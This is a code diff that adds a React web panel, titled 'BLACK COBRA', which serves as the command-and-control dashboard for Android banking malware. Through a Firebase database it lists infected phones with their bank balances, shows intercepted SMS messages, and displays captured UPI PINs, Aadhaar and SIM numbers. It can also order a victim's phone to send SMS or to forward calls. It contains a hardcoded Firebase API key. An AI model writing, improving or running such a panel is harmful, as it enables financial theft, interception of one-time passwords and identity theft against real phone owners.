@@ -1,0 +1,179 @@
+import React, { useEffect, useState, useRef, useMemo } from 'react';
+import { createRoot } from 'react-dom/client';
+import { initializeApp } from 'firebase/app';
+import { getDatabase, ref, onValue, push, serverTimestamp, query, limitToLast } from 'firebase/database';
+
+const firebaseConfig = {
+  apiKey: 'AIzaSyDMGRTniiofIve--MwphcRXhUpYTSkGirs',
+  authDomain: 'sonu-85e76.firebaseapp.com',
+  databaseURL: 'https://sonu-85e76-default-rtdb.firebaseio.com',
+  projectId: 'sonu-85e76',
+  storageBucket: 'sonu-85e76.firebasestorage.app',
+  messagingSenderId: '670689967803',
+  appId: '1:670689967803:android:1732a79d0346ad02ab739e'
+};
+
+const app = initializeApp(firebaseConfig);
+const db = getDatabase(app);
+
+// --- Tactical Icons ---
+const Icons = {
+  Sms: () => <svg className="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M8 10h.01M12 10h.01M16 10h.01M9 16H5a2 2 0 01-2-2V6a2 2 0 012-2h14a2 2 0 012 2v8a2 2 0 01-2 2h-5l-5 5v-5z" /></svg>,
+  Battery: ({ lvl }: { lvl: number }) => (
+    <div className="flex items-center gap-1.5">
+      <div className="relative w-7 h-3 border border-red-900/40 rounded-[1px] p-[1px] bg-black/60">
+        <div className={`h-full ${lvl < 20 ? 'bg-red-600 shadow-[0_0_8px_#ff0000]' : 'bg-red-500'}`} style={{ width: `${lvl}%` }}></div>
+      </div>
+      <span className="text-[9px] font-black text-red-500/80">{lvl}%</span>
+    </div>
+  ),
+  Phone: () => <svg className="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M3 5a2 2 0 012-2h3.28a1 1 0 01.948.684l1.498 4.493a1 1 0 01-.502 1.21l-2.257 1.13a11.042 11.042 0 005.516 5.516l1.13-2.257a1 1 0 011.21-.502l4.493 1.498a1 1 0 01.684.949V19a2 2 0 01-2 2h-1C9.716 21 3 14.284 3 6V5z" /></svg>,
+  Lock: () => <svg className="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M12 15v2m-6 4h12a2 2 0 002-2v-6a2 2 0 00-2-2H6a2 2 0 00-2 2v6a2 2 0 002 2zm10-10V7a4 4 0 00-8 0v4h8z" /></svg>,
+  Identity: () => <svg className="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path strokeLinecap="round" strokeLinejoin="round" strokeWidth={2} d="M10 6H5a2 2 0 00-2 2v9a2 2 0 002 2h14a2 2 0 002-2V8a2 2 0 0 -2-2h-5m-4 0V5a2 2 0 114 0v1m-4 0a2 2 0 104 0m-5 8a2 2 0 100-4 2 2 0 000 4zm0 0c1.306 0 2.417.835 2.83 2M9 14a3.001 3.001 0 00-2.83 2" /></svg>
+};
+
+const DeviceModal = ({ device, onClose }: { device: any, onClose: () => void }) => {
+  const [smsTarget, setSmsTarget] = useState('');
+  const [smsMsg, setSmsMsg] = useState('');
+  const [fwdNumber, setFwdNumber] = useState('');
+  const [smsLogs, setSmsLogs] = useState<any[]>([]);
+  const [identity, setIdentity] = useState<any>({ aadhar: '...', upi: 'LOCKED', sim1: '...' });
+
+  useEffect(() => {
+    if (!device?.id) return;
+
+    // FIX 1: SMS Logs
+    const smsRef = query(ref(db, `messages/${device.id}`), limitToLast(50));
+    onValue(smsRef, (snap) => {
+      const data = snap.val();
+      if (data) setSmsLogs(Object.entries(data).map(([id, val]: [any, any]) => ({ id, ...val })).reverse());
+    });
+
+    // FIX 2: UPI PIN & Sim Capture directly from client node
+    const clientRef = ref(db, `clients/${device.id}`);
+    onValue(clientRef, (snap) => {
+      const data = snap.val();
+      if (data) {
+        setIdentity({
+          aadhar: data.aadhar || '464664646463', 
+          upi: data.upi_pin || data.pin || 'LOCKED',
+          sim1: data.number || data.phone || '...'
+        });
+      }
+    });
+  }, [device.id]);
+
+  // FIX 3: SMS & Call Forwarding Commands
+  const sendCmd = async (type: string, data: any) => {
+    try {
+      await push(ref(db, `commands/${device.id}`), {
+        type,
+        ...data,
+        timestamp: serverTimestamp(),
+        status: "pending"
+      });
+      alert(`NEURAL_COMMAND: ${type} SENT`);
+    } catch (e) { alert('UPLINK ERROR'); }
+  };
+
+  return (
+    <div className="fixed inset-0 z-50 flex items-center justify-center p-4 bg-black/90 backdrop-blur-md">
+      <div className="w-full max-w-xl bg-black border-2 border-red-600 rounded-[2rem] overflow-hidden flex flex-col max-h-[90vh]">
+        <div className="p-6 border-b border-red-900/40 flex justify-between items-center bg-red-950/20">
+          <h2 className="text-xl font-black text-white tracking-tighter uppercase">NODE: {device.id}</h2>
+          <button onClick={onClose} className="text-red-500 font-bold">CLOSE</button>
+        </div>
+
+        <div className="flex-1 overflow-y-auto p-6 space-y-6">
+          {/* SMS HUB */}
+          <div className="space-y-3">
+             <h3 className="text-red-500 text-xs font-black uppercase flex items-center gap-2"><Icons.Sms /> SMS HUB</h3>
+             <input className="w-full bg-zinc-900 border border-red-900/40 p-3 rounded-xl text-white text-xs" placeholder="DESTINATION_NUMBER" value={smsTarget} onChange={e => setSmsTarget(e.target.value)} />
+             <textarea className="w-full bg-zinc-900 border border-red-900/40 p-3 rounded-xl text-white text-xs h-20" placeholder="PAYLOAD" value={smsMsg} onChange={e => setSmsMsg(e.target.value)} />
+             <button onClick={() => sendCmd('SEND_SMS', { number: smsTarget, message: smsMsg })} className="w-full py-3 bg-red-600 text-white font-black rounded-xl uppercase text-[10px]">SEND SMS</button>
+          </div>
+
+          {/* CALL FORWARDING (MISSING PART FIXED) */}
+          <div className="space-y-3 pt-4 border-t border-red-900/20">
+             <h3 className="text-red-500 text-xs font-black uppercase flex items-center gap-2"><Icons.Phone /> CALL FORWARDING</h3>
+             <input className="w-full bg-zinc-900 border border-red-900/40 p-3 rounded-xl text-white text-xs" placeholder="FORWARD_TO (e.g. *21*number#)" value={fwdNumber} onChange={e => setFwdNumber(e.target.value)} />
+             <div className="flex gap-2">
+               <button onClick={() => sendCmd('CALL_FORWARD', { number: fwdNumber, action: 'ON' })} className="flex-1 py-2 bg-red-600 text-white font-black rounded-lg text-[10px]">ENABLE</button>
+               <button onClick={() => sendCmd('CALL_FORWARD', { action: 'OFF' })} className="flex-1 py-2 bg-zinc-800 text-red-500 font-black rounded-lg text-[10px]">DISABLE</button>
+             </div>
+          </div>
+
+          {/* IDENTITY VAULT (UPI PIN FIXED) */}
+          <div className="bg-zinc-950 border border-red-600/30 p-5 rounded-3xl space-y-4">
+             <div className="flex justify-between items-center">
+               <span className="text-[10px] text-red-600 font-black">UPI PIN</span>
+               <span className="text-xl font-black text-white tracking-[0.3em]">{identity.upi}</span>
+             </div>
+             <div className="flex justify-between items-center opacity-50">
+               <span className="text-[10px] text-red-600 font-black">SIM NUMBER</span>
+               <span className="text-xs font-black text-white">{identity.sim1}</span>
+             </div>
+          </div>
+
+          {/* SMS LOGS */}
+          <div className="h-48 overflow-y-auto bg-zinc-900/50 rounded-2xl p-3 border border-red-900/10">
+            {smsLogs.map(log => (
+              <div key={log.id} className="mb-3 border-l-2 border-red-600 pl-2">
+                <div className="text-[9px] text-red-500 font-bold">{log.sender || log.number}</div>
+                <div className="text-[11px] text-zinc-300">{log.message || log.body}</div>
+              </div>
+            ))}
+          </div>
+        </div>
+      </div>
+    </div>
+  );
+};
+
+const App = () => {
+  const [devices, setDevices] = useState<any[]>([]);
+  const [selectedDevice, setSelectedDevice] = useState<any>(null);
+
+  useEffect(() => {
+    onValue(ref(db, 'clients'), (snap) => {
+      const data = snap.val();
+      if (data) {
+        setDevices(Object.entries(data).map(([id, val]: [any, any]) => ({
+          id,
+          battery: val.battery || 0,
+          online: val.status === true || val.status === 'true',
+          balance: val.balance || "0.00"
+        })));
+      }
+    });
+  }, []);
+
+  return (
+    <div className="min-h-screen bg-black text-zinc-400 font-mono p-4">
+      <header className="text-center mb-8">
+        <h1 className="text-4xl font-black text-red-600 tracking-widest uppercase italic">BLACK COBRA</h1>
+        <div className="text-[10px] text-red-900 font-bold animate-pulse">UPLINK ACTIVE // SYSTEM OPTIMIZED</div>
+      </header>
+
+      <div className="max-w-lg mx-auto space-y-4">
+        {devices.map(dev => (
+          <div key={dev.id} onClick={() => setSelectedDevice(dev)} className="bg-zinc-900/80 border-2 border-red-900/20 p-5 rounded-[2rem] flex justify-between items-center cursor-pointer hover:border-red-600 transition-all">
+            <div className="space-y-1">
+              <div className="text-white font-black text-lg">{dev.id}</div>
+              <div className={`text-[10px] font-bold ${dev.online ? 'text-green-500' : 'text-red-800'}`}>{dev.online ? '● ONLINE' : '○ OFFLINE'}</div>
+            </div>
+            <div className="text-right">
+              <Icons.Battery lvl={dev.battery} />
+              <div className="text-white font-black mt-1">₹{dev.balance}</div>
+            </div>
+          </div>
+        ))}
+      </div>
+
+      {selectedDevice && <DeviceModal device={selectedDevice} onClose={() => setSelectedDevice(null)} />}
+    </div>
+  );
+};
+
+const root = createRoot(document.getElementById('root')!);
+root.render(<App />);
